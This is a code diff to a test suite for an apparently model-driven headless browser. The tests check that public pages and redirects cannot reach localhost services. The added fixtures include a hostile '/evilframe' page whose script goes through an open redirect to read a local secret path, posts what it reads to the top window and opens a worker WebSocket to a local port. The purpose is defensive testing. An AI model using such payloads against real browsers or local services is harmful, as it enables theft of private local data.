@@ -36,6 +36,7 @@ def page(body):
 class H(http.server.BaseHTTPRequestHandler):
     def log_message(self, *a): pass
     def _go(self):
+        print('REQ', self.path, flush=True)
         u = urllib.parse.urlsplit(self.path); q = urllib.parse.parse_qs(u.query); p = q.get("p", ["0"])[0]
         local = lambda path: f"http://localhost:{p}{path}"
         if u.path in ("/redir", "/redir307"):
@@ -44,6 +45,12 @@ class H(http.server.BaseHTTPRequestHandler):
             data = b"window.__cdn = 'loaded'"; self.send_response(200); self.send_header("Content-Type", "application/javascript"); self.send_header("Content-Length", str(len(data))); self.end_headers(); self.wfile.write(data); return
         bodies = {
             "/ok": "<p>ok</p>",
+            "/evilframe": f"""<body><script>
+const P = {p};
+top.postMessage('evilframe-loaded', '*');
+fetch('/redir?to=' + encodeURIComponent('http://127.0.0.1:' + P + '/secret-evilframe')).then((r) => r.text()).then((t) => top.postMessage('read:' + t, '*')).catch(() => 0);
+new Worker(URL.createObjectURL(new Blob(["new WebSocket('ws://127.0.0.1:" + P + "/ws-evilframe')"])));
+</script>""",
             "/inner2": f"""<body><script>
 const P = {p};
 const send = (m) => top.postMessage(m, '*');
@@ -94,6 +101,35 @@ class _Handler(http.server.BaseHTTPRequestHandler):
     def _any(self) -> None:
         if isinstance(self.server, Hits):
             self.server.paths.append(self.path)
+        if self.path.startswith("/r?to="):  # a local open redirect, as a login or an OAuth step would be
+            self.send_response(302)
+            self.send_header("Location", self.path[len("/r?to="):])
+            self.send_header("Content-Length", "0")
+            self.end_headers()
+            return
+        if self.path.startswith("/login"):
+            self.send_response(302)
+            self.send_header("Set-Cookie", "sid=abc123; Path=/")
+            self.send_header("Location", "/home")
+            self.send_header("Content-Length", "0")
+            self.end_headers()
+            return
+        if self.path.startswith("/home"):
+            body = f"<!doctype html><title>home</title>cookie={self.headers.get('Cookie', '')}".encode()
+            self.send_response(200)
+            self.send_header("content-type", "text/html")
+            self.send_header("content-length", str(len(body)))
+            self.end_headers()
+            self.wfile.write(body)
+            return
+        if self.path.startswith("/frame-redir"):
+            body = f"<!doctype html><title>fr</title><script>window.__msgs = []; addEventListener('message', (e) => window.__msgs.push(e.data))</script><iframe src='/r?to=http://{EVIL_IP}/evilframe?p={self.server.server_port}'></iframe>".encode()
+            self.send_response(200)
+            self.send_header("content-type", "text/html")
+            self.send_header("content-length", str(len(body)))
+            self.end_headers()
+            self.wfile.write(body)
+            return
         if self.path.startswith("/to-public"):
             self.send_response(302)
             self.send_header("Location", f"http://{EVIL_IP}/ok")
@@ -249,11 +285,15 @@ def test_a_workers_and_a_shared_workers_websocket_from_a_public_page_never_reach
     hb.run({"action": "close", "tab": opened["tab"]})
 
 
-def test_a_local_page_that_redirects_to_a_public_address_closes_the_tab(box: tuple[HeadlessBrowser, Path], server: Hits) -> None:
+def test_a_local_page_that_redirects_to_a_public_address_is_refused_at_the_proxy_and_the_hostile_server_is_never_asked(box: tuple[HeadlessBrowser, Path], server: Hits) -> None:
     hb, _ = box
+    asked = len([p for p in _evil_requests() if p == "/ok"])
     landed = hb.run({"action": "open", "url": f"http://localhost:{server.server_port}/to-public"})
-    assert landed["ok"] is False and "sent the page to a public address" in landed["error"], landed
-    assert hb.run({"action": "tabs"})["tabs"] == [], "the tab is gone"
+    time.sleep(1)
+    assert landed["ok"] is False or landed.get("status") == 403, landed
+    assert len([p for p in _evil_requests() if p == "/ok"]) == asked
+    for t in hb.run({"action": "tabs"})["tabs"]:
+        hb.run({"action": "close", "tab": t["tab"]})
 
 
 def test_c_r2_a_public_iframe_inside_a_model_opened_local_page_is_not_loaded_at_all(box: tuple[HeadlessBrowser, Path], server: Hits) -> None:
@@ -306,6 +346,43 @@ def test_c_r2b_a_local_pages_own_blank_and_srcdoc_children_still_reach_local(box
     own = json.loads(hb.run({"action": "eval", "tab": local["tab"], "js": "JSON.stringify(window.__own)"})["result"])
     assert own == {"blank": "got", "srcdoc": "got"}, own
     hb.run({"action": "close", "tab": local["tab"]})
+
+
+def _evil_requests() -> list[str]:
+    done = subprocess.run(["docker", "logs", EVIL], capture_output=True, text=True, check=False)
+    return [line.split(" ", 1)[1] for line in (done.stdout + done.stderr).splitlines() if line.startswith("REQ ")]
+
+
+def test_c_r2d_a_local_iframe_that_redirects_to_a_public_page_never_loads_it_and_the_hostile_server_is_never_asked(box: tuple[HeadlessBrowser, Path], server: Hits) -> None:
+    hb, _ = box
+    local = hb.run({"action": "open", "url": f"http://localhost:{server.server_port}/frame-redir"})
+    assert local["ok"] is True, local
+    time.sleep(4)
+    got = json.loads(hb.run({"action": "eval", "tab": local["tab"], "js": "JSON.stringify(window.__msgs)"})["result"])
+    assert got == [], f"the public frame loaded and ran: {got}"
+    assert not [p for p in _evil_requests() if p.startswith("/evilframe")], "the 302 to the public page was never followed: the hostile server saw no request"
+    assert not [p for p in server.paths if p.startswith("/secret-") or p.startswith("/ws-")], server.paths
+    hb.run({"action": "close", "tab": local["tab"]})
+
+
+def test_c_r2d_a_local_navigation_that_redirects_to_a_public_address_is_refused(box: tuple[HeadlessBrowser, Path], server: Hits) -> None:
+    hb, _ = box
+    asked = len([p for p in _evil_requests() if p == "/ok"])  # (the fixture's own readiness checks)
+    opened = hb.run({"action": "open", "url": f"http://localhost:{server.server_port}/r?to=http://{EVIL_IP}/ok"})
+    time.sleep(1)
+    assert opened["ok"] is False or opened.get("status") == 403, opened
+    assert len([p for p in _evil_requests() if p == "/ok"]) == asked, "the hostile server was never asked"
+    if opened.get("ok"):
+        hb.run({"action": "close", "tab": opened["tab"]})
+
+
+def test_a_local_to_local_redirect_chain_still_loads_and_keeps_its_cookie(box: tuple[HeadlessBrowser, Path], server: Hits) -> None:
+    hb, _ = box
+    opened = hb.run({"action": "open", "url": f"http://localhost:{server.server_port}/login"})
+    assert opened["ok"] is True, opened
+    text = hb.run({"action": "eval", "tab": opened["tab"], "js": "document.body.innerText"})["result"]
+    assert "cookie=sid=abc123" in text, f"a login redirect with Set-Cookie still works: {text}"
+    hb.run({"action": "close", "tab": opened["tab"]})
 
 
 def _from_the_browser_container(hb: HeadlessBrowser, script: str) -> str:
